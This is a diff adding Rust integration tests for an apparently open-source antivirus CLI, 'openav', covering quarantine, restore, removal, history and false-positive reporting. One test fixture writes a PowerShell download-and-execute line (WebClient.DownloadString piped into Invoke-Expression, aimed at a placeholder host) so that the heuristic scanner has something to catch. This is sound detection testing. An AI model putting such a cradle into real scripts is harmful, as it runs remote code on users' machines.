@@ -107,6 +107,7 @@ fn status_json_is_machine_readable() {
     assert_eq!(value["tool"], "openav");
     assert_eq!(value["heuristics"], true);
     assert_eq!(value["file_analysis"], true);
+    assert_eq!(value["threat_management"], true);
     assert_eq!(value["real_time_protection"], false);
     assert!(value["signature_database"]["signatures"].as_u64().unwrap() >= 1);
 }
@@ -333,4 +334,209 @@ fn analyze_reports_heuristic_score_and_rules() {
     assert!(heuristics["score"].as_u64().unwrap() >= 50);
     assert_eq!(heuristics["triggered"], true);
     assert!(!heuristics["matched_rules"].as_array().unwrap().is_empty());
+}
+
+fn signature_db(dir: &TempDir, content: &[u8]) -> PathBuf {
+    dir.write(
+        "test.sigdb",
+        format!(
+            "openav-sigdb 1\nname Test Database\nsha256 {} high malware Test.Threat\n",
+            sha256_hex(content)
+        )
+        .as_bytes(),
+    )
+}
+
+fn scan_with_actions(file: &Path, database: &Path, data_dir: &Path, extra: &[&str]) -> Output {
+    let mut args = vec![
+        "scan",
+        "file",
+        file.to_str().unwrap(),
+        "--signatures",
+        database.to_str().unwrap(),
+        "--data-dir",
+        data_dir.to_str().unwrap(),
+    ];
+    args.extend_from_slice(extra);
+    run(args)
+}
+
+#[test]
+fn quarantine_restore_workflow() {
+    let dir = TempDir::new("quarantine-flow");
+    let content = b"quarantine fixture";
+    let file = dir.write("sample.bin", content);
+    let database = signature_db(&dir, content);
+    let data_dir = dir.path().join("data");
+    let data_arg = data_dir.to_str().unwrap();
+
+    let output = scan_with_actions(&file, &database, &data_dir, &["--quarantine", "--json"]);
+    assert_eq!(output.status.code(), Some(1), "stderr: {}", stderr(&output));
+    assert!(!file.exists(), "detected file should be quarantined");
+
+    let value = json(&output);
+    let threat_id = value["threat_actions"][0]["id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    assert_eq!(value["threat_actions"][0]["action"], "quarantined");
+
+    let listed = json(&run([
+        "quarantine",
+        "list",
+        "--data-dir",
+        data_arg,
+        "--json",
+    ]));
+    let entries = listed["quarantine"].as_array().unwrap();
+    assert_eq!(entries.len(), 1);
+    assert_eq!(entries[0]["id"], threat_id);
+
+    let restored = run([
+        "quarantine",
+        "restore",
+        threat_id.as_str(),
+        "--data-dir",
+        data_arg,
+    ]);
+    assert!(restored.status.success(), "stderr: {}", stderr(&restored));
+    assert_eq!(fs::read(&file).unwrap(), content);
+
+    let listed = json(&run([
+        "quarantine",
+        "list",
+        "--data-dir",
+        data_arg,
+        "--json",
+    ]));
+    assert!(listed["quarantine"].as_array().unwrap().is_empty());
+
+    let history = json(&run(["history", "list", "--data-dir", data_arg, "--json"]));
+    assert_eq!(history["history"][0]["action"], "restored");
+}
+
+#[test]
+fn heuristic_quarantine_requires_opt_in() {
+    let dir = TempDir::new("quarantine-heuristic");
+    let file = dir.write(
+        "loader.ps1",
+        b"$c = New-Object Net.WebClient\nInvoke-Expression $c.DownloadString('http://example.invalid/x')\n",
+    );
+    let data_dir = dir.path().join("data");
+    let data_arg = data_dir.to_str().unwrap();
+
+    let output = run([
+        "scan",
+        "file",
+        file.to_str().unwrap(),
+        "--quarantine",
+        "--data-dir",
+        data_arg,
+    ]);
+    assert_eq!(output.status.code(), Some(1));
+    assert!(
+        file.exists(),
+        "suspicious finding must not be quarantined by default"
+    );
+    let listed = json(&run([
+        "quarantine",
+        "list",
+        "--data-dir",
+        data_arg,
+        "--json",
+    ]));
+    assert!(listed["quarantine"].as_array().unwrap().is_empty());
+
+    let output = run([
+        "scan",
+        "file",
+        file.to_str().unwrap(),
+        "--quarantine",
+        "--quarantine-suspicious",
+        "--data-dir",
+        data_arg,
+    ]);
+    assert_eq!(output.status.code(), Some(1));
+    assert!(!file.exists());
+    let listed = json(&run([
+        "quarantine",
+        "list",
+        "--data-dir",
+        data_arg,
+        "--json",
+    ]));
+    assert_eq!(listed["quarantine"].as_array().unwrap().len(), 1);
+}
+
+#[test]
+fn history_records_detections_and_false_positives() {
+    let dir = TempDir::new("history-flow");
+    let content = b"history fixture";
+    let file = dir.write("sample.bin", content);
+    let database = signature_db(&dir, content);
+    let data_dir = dir.path().join("data");
+    let data_arg = data_dir.to_str().unwrap();
+
+    let output = scan_with_actions(&file, &database, &data_dir, &["--history"]);
+    assert_eq!(output.status.code(), Some(1));
+    assert!(file.exists(), "history alone must not touch the file");
+
+    let history = json(&run(["history", "list", "--data-dir", data_arg, "--json"]));
+    let threat_id = history["history"][0]["id"].as_str().unwrap().to_string();
+    assert_eq!(history["history"][0]["action"], "detected");
+
+    let marked = run([
+        "history",
+        "false-positive",
+        threat_id.as_str(),
+        "--note",
+        "legitimate tool",
+        "--data-dir",
+        data_arg,
+    ]);
+    assert!(marked.status.success(), "stderr: {}", stderr(&marked));
+
+    let history = json(&run(["history", "list", "--data-dir", data_arg, "--json"]));
+    assert_eq!(history["history"][0]["action"], "reported-false-positive");
+    assert_eq!(history["history"][0]["note"], "legitimate tool");
+}
+
+#[test]
+fn quarantine_remove_deletes_entry() {
+    let dir = TempDir::new("quarantine-remove");
+    let content = b"remove fixture";
+    let file = dir.write("sample.bin", content);
+    let database = signature_db(&dir, content);
+    let data_dir = dir.path().join("data");
+    let data_arg = data_dir.to_str().unwrap();
+
+    let output = scan_with_actions(&file, &database, &data_dir, &["--quarantine"]);
+    assert_eq!(output.status.code(), Some(1));
+
+    let listed = json(&run([
+        "quarantine",
+        "list",
+        "--data-dir",
+        data_arg,
+        "--json",
+    ]));
+    let threat_id = listed["quarantine"][0]["id"].as_str().unwrap().to_string();
+
+    let removed = run([
+        "quarantine",
+        "remove",
+        threat_id.as_str(),
+        "--data-dir",
+        data_arg,
+    ]);
+    assert!(removed.status.success(), "stderr: {}", stderr(&removed));
+
+    let listed = json(&run([
+        "quarantine",
+        "list",
+        "--data-dir",
+        data_arg,
+        "--json",
+    ]));
+    assert!(listed["quarantine"].as_array().unwrap().is_empty());
 }
